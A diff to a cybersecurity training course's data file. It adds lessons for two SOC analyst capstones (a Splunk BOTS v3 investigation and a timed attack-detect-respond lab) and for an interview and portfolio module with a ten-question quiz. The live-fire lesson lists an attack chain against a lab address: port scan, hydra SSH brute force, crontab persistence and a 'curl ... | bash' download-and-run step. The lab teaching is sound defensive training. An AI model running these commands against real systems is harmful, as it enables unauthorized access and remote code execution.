@@ -1353,11 +1353,25 @@ window.COURSE = {
       title: "Capstone A: dataset investigation",
       blurb: "A full intrusion on Splunk BOTS v3. Timeline, indicators, root cause, containment.",
       soccer: "No hints on this one. You have the method now.",
-      draft: true,
       lessons: [
-        L("The brief and the dataset", "Reading", 10, null),
-        L("Working the investigation", "Practice", 60, null),
-        L("Writing the report", "Practice", 30, null)
+        L("The brief and the dataset", "Reading", 10, [
+          { p: "BOTS v3 is a real intrusion, captured in Splunk's Boss of the SOC competition and published as a pre-indexed app. It is messy in the way real data is messy: multiple hosts, several accounts, some of the activity legitimate and some not, and no pointer telling you which is which." },
+          { p: "Install it as a Splunk app, then confirm the indexes are populated before you start. A hunt on empty indexes produces confident nonsense." },
+          { code: "# confirm the data is there\n| metadata type=sourcetypes index=botsv3\n| sort - totalCount\n\n| tstats count where index=botsv3 by host\n| sort - count" },
+          { p: "The brief: find the intrusion, establish how it started, what it did, which accounts and hosts it touched, and recommend containment. Nobody will tell you whether you got it right until you submit the report, which is exactly how the job works." },
+          { callout: { eyebrow: "Method over memory", p: "You are not expected to know the answer. You are expected to show the path: hypothesis, query, evidence, conclusion, next query." } }
+        ]),
+        L("Working the investigation", "Practice", 60, [
+          { p: "Start wide and narrow with evidence. The order that works: what hosts exist, what sourcetypes cover them, which accounts authenticate where, then which of those events are rare." },
+          { code: "# who logged in, from where, and how often\nindex=botsv3 sourcetype=WinEventLog:Security EventCode=4624\n| stats count values(Logon_Type) as types by src_ip, dest, Account_Name\n| sort - count\n\n# what is rare on this estate\nindex=botsv3 earliest=0\n| stats count by sourcetype, host\n| eventstats avg(count) as avg stdev(count) as sd\n| eval z = (count - avg) / sd\n| where abs(z) > 2" },
+          { p: "Keep a running timeline as you go, in a file, with timestamps and the query that produced each row. Reconstruction at the end from memory always loses the thread, and the timeline is the deliverable." },
+          { p: "When you find one host, pivot rather than celebrate: same account elsewhere, same binary elsewhere, same destination IP from anywhere. One compromised host is a symptom; the question is how many." }
+        ]),
+        L("Writing the report", "Practice", 30, [
+          { p: "Six sections, in this order: executive summary in plain language, timeline, affected assets and accounts, root cause, indicators, containment and remediation. Anything that cannot be traced to a query does not belong in it." },
+          { ul: ["<strong>Executive summary</strong>: four sentences a non-technical manager can repeat.", "<strong>Timeline</strong>: UTC, one row per event, with the source of each.", "<strong>Root cause</strong>: the earliest event you can defend, and your confidence in it.", "<strong>Indicators</strong>: only ones you would actually block, with a note on whether they are still live.", "<strong>Containment</strong>: what to isolate, disable, reset, and in what order.", "<strong>Gaps</strong>: what you could not determine and which log source would have told you."] },
+          { p: "The gaps section is graded. An investigation that claims completeness on a dataset with missing telemetry is a report that has not understood its own evidence." }
+        ])
       ],
       practical: { slug: "bots-v3", title: "BOTS v3 investigation", min: 300, xp: 400, brief: "A full intrusion on a real dataset: Splunk BOTS v3, pre-indexed, 320 MB, no licence limits. Deliver an investigation report with timeline, indicators, root cause and a containment recommendation. Graded against a rubric.", steps: [{ t: "Install the dataset", s: "Pre-indexed app" }, { t: "Scope the intrusion", s: "Hosts and accounts" }, { t: "Build the timeline", s: "Ordered, defended" }, { t: "Write the report", s: "Rubric graded" }] },
       test: { count: 0, pass: 80, questions: [] }
@@ -1368,11 +1382,25 @@ window.COURSE = {
       title: "Capstone B: live-fire",
       blurb: "Attack, detect, triage, respond. Three hours, timed, like a shift.",
       soccer: "Three hours on the clock. Snapshot first, then go.",
-      draft: true,
       lessons: [
-        L("The scenario", "Reading", 10, null),
-        L("Timed live-fire", "Practice", 180, null),
-        L("The report and the detection", "Practice", 30, null)
+        L("The scenario", "Reading", 10, [
+          { p: "You are the analyst on shift. A Linux web server and a Windows workstation sit in your lab, Wazuh and Splunk are watching both, and someone is going to attack them. You will not be told when." },
+          { p: "Before the clock starts: snapshot both VMs, confirm the agents are reporting, and confirm your alerts actually fire on a known test. An exercise where the detection pipeline was broken the whole time teaches you nothing." },
+          { code: "# confirm the pipeline before you start\n# on the Wazuh manager\ntail -f /var/ossec/logs/alerts/alerts.log\n\n# on the agent\nsudo systemctl status wazuh-agent\n\n# prove an alert arrives\nsudo su - ; id   # triggers a privilege escalation rule on most configs" },
+          { p: "Rules: no hints during the three hours, notes in one file with timestamps, and every action you take recorded as if a colleague will review it. Because they will." }
+        ]),
+        L("Timed live-fire", "Practice", 180, [
+          { p: "Attack phase, from Kali: reconnaissance, one initial access, one persistence mechanism, one privilege escalation, one lateral move. Chain them so each step depends on the last, because that is what makes the detection side realistic." },
+          { code: "# a chain, in the order that makes detection interesting\nnmap -sV -p- 10.10.10.20\nhydra -l www-data -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.20\nssh www-data@10.10.10.20\n# on the host\ncrontab -e            # persistence\nsudo -l               # what can this user run\ncurl http://10.10.10.10/tool.sh | bash" },
+          { p: "Then switch sides. Triage what you generated: which alerts fired, which did not, and for the ones that did, was the ticket you would write accurate. Time yourself per alert, because speed under load is the thing being trained." },
+          { p: "Deliberately leave one technique undetected. The gap is the lesson: you now know exactly what to write a detection for, and you can prove it was missing." },
+          { callout: { eyebrow: "If it breaks", p: "A dead agent or a full disk is part of the exercise. Diagnose it the way you would on shift, and note the time you lost." } }
+        ]),
+        L("The report and the detection", "Practice", 30, [
+          { p: "Two deliverables. An incident report covering what happened, in what order, what you detected and what you missed. And one new detection rule, written from the technique you did not catch, tested against your own attack." },
+          { code: "# the rule has to be provable\n# before: your attack produced zero alerts\n# after:  the rule fires on your attack and not on a normal day\n\nindex=wazuh rule.id=* \"crontab\"\n| stats count by agent.name, data.srcuser\n| where count > 0" },
+          { p: "Restore both snapshots when you are done. A lab you cannot reset is a lab you stop using." }
+        ])
       ],
       practical: { slug: "live-fire", title: "Three hours on the clock", min: 210, xp: 400, brief: "Attack from Kali, detect in Wazuh and Splunk, triage, then respond: isolate, block, remove persistence, report. Timed at three hours so it feels like a shift rather than an exercise.", steps: [{ t: "Snapshot", s: "Both VMs" }, { t: "Attack from Kali", s: "Chained techniques" }, { t: "Detect and triage", s: "Under time pressure" }, { t: "Respond and report", s: "Isolate, block, remove" }] },
       test: { count: 0, pass: 80, questions: [] }
@@ -1383,18 +1411,61 @@ window.COURSE = {
       title: "Interview and portfolio readiness",
       blurb: "The questions an L1 interview actually asks, and the portfolio that answers them before you speak.",
       soccer: "Six write-ups from M10 to M21 and you walk in with proof, not adjectives.",
-      draft: true,
       lessons: [
-        L("The questions an L1 interview asks", "Reading", 12, null),
-        L("Answering a triage scenario with a method", "Reading", 11, null),
-        L("The certification map", "Reading", 10, null),
-        L("CV and LinkedIn from your own practicals", "Reading", 10, null),
-        L("Gulf market reality", "Reading", 10, null),
-        L("Build the portfolio page", "Practice", 25, null),
-        L("The mock interview", "Practice", 60, null)
+        L("The questions an L1 interview asks", "Reading", 12, [
+          { p: "The interview is not a trivia test. It is a check on whether you can be trusted with a queue at 3am. Almost every question is one of five, wearing different clothes." },
+          { ul: ["<strong>Can you read a log?</strong> 'Here is a firewall line, what happened?' They want the fields named and the meaning stated, not a story.", "<strong>Do you have a method?</strong> 'An alert says a host is beaconing. Walk me through it.' They want order, not speed.", "<strong>Do you know what you do not know?</strong> 'You cannot tell if this is malicious. What now?' Escalation with evidence is the right answer.", "<strong>Can you write?</strong> A ticket or a report sample usually decides it.", "<strong>Will you be a problem on shift?</strong> Handover, escalation, honesty about a miss."] },
+          { p: "Prepare six stories: a phishing triage, a false positive you closed properly, a detection you wrote, a hunt that found nothing, an escalation you got right, and a mistake you caught. Each one told in under two minutes, each ending in what you learned." }
+        ]),
+        L("Answering a triage scenario with a method", "Reading", 11, [
+          { p: "When they give you a scenario, say the method out loud. It is the single strongest thing you can do in an L1 interview, because it shows the queue would be safe in your hands." },
+          { code: "# say it in this order, every time\n1. what the alert says, in one sentence\n2. what I would confirm first, and in which tool\n3. what would make it benign, and what would make it worse\n4. what I would do with each outcome\n5. who I would tell, and when" },
+          { p: "Then stop talking. The most common interview mistake is filling silence with speculation about the attacker. Say what you would check, say what you would not guess, and wait for the next question." },
+          { callout: { eyebrow: "The line that lands", p: "I would not know until I looked at the process tree, and if it is not there I would say so in the ticket. It is honest, it is specific, and it is what the job sounds like." } }
+        ]),
+        L("The certification map", "Reading", 10, [
+          { p: "Certifications open doors and do not make you an analyst. The order that pays off fastest for an L1 role, with what each one actually buys you." },
+          { ul: ["<strong>CompTIA Security+</strong>: the HR filter in most Gulf and enterprise postings. Broad, cheap, no lab work. Worth having first.", "<strong>Blue Team Level 1 (BTL1)</strong>: practical, hands-on, a lab-based exam that mirrors the job. The strongest single signal for an L1 hire.", "<strong>TryHackMe SAL1</strong>: newer, practical, cheaper, similar signal to BTL1.", "<strong>CompTIA CySA+</strong>: analyst-flavoured, more theory, useful once you are in.", "<strong>GIAC GSEC / GCIH</strong>: excellent and expensive. Usually employer-funded, later.", "<strong>Microsoft SC-200</strong>: worth it if the employer runs Sentinel."] },
+          { p: "One practical certification beats three theory ones. If you can only afford one, buy the one with a lab exam, and put the practicals from this course next to it on the CV." }
+        ]),
+        L("CV and LinkedIn from your own practicals", "Reading", 10, [
+          { p: "A junior CV has no job to describe, so the practicals are the experience section. Write them as work, with the outcome, not as coursework." },
+          { code: "# weak\nCompleted SOC analyst course. Learned Splunk, Wazuh, MITRE ATT&CK.\n\n# strong\nBuilt a home SOC: Splunk and Wazuh on three VMs, Sysmon and auditd shipped\nin, 14 custom detections mapped to ATT&CK. Investigated a full intrusion on\nSplunk BOTS v3 and produced a timeline, root cause and containment plan.\nRan a timed attack-detect-respond exercise from Kali and wrote the detection\nfor the one technique my rules missed." },
+          { p: "Same facts, different claim. The second one says you have done the work and can describe it. Link the portfolio page at the top; recruiters click it more often than they read the second page." },
+          { p: "On LinkedIn, put the tools you have actually used in the headline, not 'aspiring SOC analyst'. Aspiring is what everyone writes; 'Splunk, Wazuh, Sysmon, ATT&CK, home lab' is what gets past a keyword search." }
+        ]),
+        L("Gulf market reality", "Reading", 10, [
+          { p: "The market you are hiring into has specific shapes worth knowing before you apply, because they change what to lead with." },
+          { ul: ["<strong>MSSPs hire juniors</strong>: managed security providers in Dubai, Riyadh and Doha run 24/7 shifts and hire in batches. It is the standard entry point and the fastest learning curve.", "<strong>Shift work is normal</strong>: nights and weekends are part of the job. Say yes to it in the interview and you move up the list.", "<strong>Arabic helps</strong>: not required for the technical work, but it matters for report writing and for client-facing roles.", "<strong>Certification-driven HR</strong>: many postings list Security+ as a hard requirement. Get it even if you think it is easy.", "<strong>Banking and energy pay best</strong>: they also interview hardest on process and documentation, which is why the writing modules matter."] },
+          { p: "Apply to MSSPs first even if the salary is lower. Eighteen months of real queue time is worth more than a year of waiting for a bank to hire a junior with no production experience." }
+        ]),
+        L("Build the portfolio page", "Practice", 25, [
+          { p: "One page, public, six write-ups from Modules 10 to 21: a phishing triage, a network alert, a Windows investigation, a detection you wrote, the BOTS v3 investigation, and the live-fire report." },
+          { p: "Each write-up: the alert, what you checked, what you found, what you decided, what you would do differently. Sanitise anything from a real employer, and never publish data you do not own." },
+          { p: "Put the page in the CV header and in your LinkedIn featured section. It is the difference between claiming the skill and showing it." }
+        ]),
+        L("The mock interview", "Practice", 60, [
+          { p: "Sixty minutes, scenario-based, run as a real interview: five scenarios, no preparation between them, and a written ticket after each. I grade against the same rubric a hiring manager uses." },
+          { p: "The rubric: method stated, correct first check, honest about uncertainty, escalation appropriate, ticket readable. Four out of five is a hire at L1. Two or fewer means go back to the module that covers the gap." },
+          { p: "Record yourself if you can. The gap between what you know and what you say out loud is the thing interviews expose, and it closes only by practising out loud." }
+        ])
       ],
       practical: { slug: "portfolio", title: "Portfolio and mock interview", min: 90, xp: 240, brief: "A portfolio page with six write-ups from M10 to M21, then a 60-minute scenario-based mock interview that I run and grade.", steps: [{ t: "Pick six write-ups", s: "M10 to M21" }, { t: "Build the page", s: "Public, linked" }, { t: "Sit the mock", s: "60 minutes, graded" }, { t: "Fix the gaps", s: "From the feedback" }] },
-      test: { count: 0, pass: 80, questions: [] }
+      test: {
+        count: 10, pass: 80,
+        questions: [
+          { cat: "Interview", q: "What are L1 interview questions really testing?", opts: ["Memorised tool commands", "Whether you can be trusted with a live queue", "Certification count", "Speed of typing"], a: 1, why: "Everything asked is a proxy for: would this person be safe on shift at 3am." },
+          { cat: "Interview", q: "You are given a scenario and do not know the answer. What is the best move?", opts: ["Guess confidently", "State your method, say what you would check first, and say what you would not guess", "Change the subject", "Ask for a hint"], a: 1, why: "A stated method and honest uncertainty is exactly what the job sounds like." },
+          { cat: "Interview", q: "How long should a prepared story run?", opts: ["Under two minutes, ending in what you learned", "As long as needed to be complete", "Thirty seconds", "Five minutes with full detail"], a: 0, why: "Two minutes keeps attention and leaves room for the follow-up question, which is where you win." },
+          { cat: "Certifications", q: "Which certification is the strongest single signal for an L1 hire?", opts: ["Security+", "A practical lab-exam certification such as BTL1", "ITIL Foundation", "CCNA"], a: 1, why: "A hands-on exam proves you can do the work. Security+ mostly clears an HR filter." },
+          { cat: "Certifications", q: "Why get Security+ even if you think it is easy?", opts: ["It teaches the most", "Many postings list it as a hard requirement", "It is the cheapest", "It never expires"], a: 1, why: "It is a filter, not an education. Filters are cheap to pass and expensive to skip." },
+          { cat: "CV", q: "How should practicals appear on a junior CV?", opts: ["As a course list", "As work: what you built, what it produced, what you investigated", "Under hobbies", "Only if asked"], a: 1, why: "With no job to describe, the practicals are the experience section and should read like experience." },
+          { cat: "CV", q: "What belongs in a LinkedIn headline instead of 'aspiring SOC analyst'?", opts: ["Your degree", "The tools you have actually used", "Your location", "Your availability"], a: 1, why: "Recruiters search by tool name. 'Aspiring' matches nothing anyone searches for." },
+          { cat: "Market", q: "What is the standard entry point in the Gulf market?", opts: ["Banking SOC directly", "An MSSP running 24/7 shifts", "Government CERT", "Freelance consulting"], a: 1, why: "MSSPs hire juniors in batches, and shift experience is the fastest learning curve." },
+          { cat: "Portfolio", q: "What makes a portfolio write-up credible?", opts: ["Length", "The alert, what you checked, what you found, what you decided, what you would change", "Screenshots of tools", "A list of certifications"], a: 1, why: "The decision and the reasoning are the evidence. Screenshots prove you opened a tool, not that you can triage." },
+          { cat: "Readiness", q: "In the mock interview rubric, which combination means hire at L1?", opts: ["Four of five: method, first check, honesty, escalation, ticket", "Perfect recall of ATT&CK technique numbers", "Five years of experience", "Two of five, done fast"], a: 0, why: "The five behaviours map directly onto what a shift needs from a junior." }
+        ]
+      }
     }
   ],
 
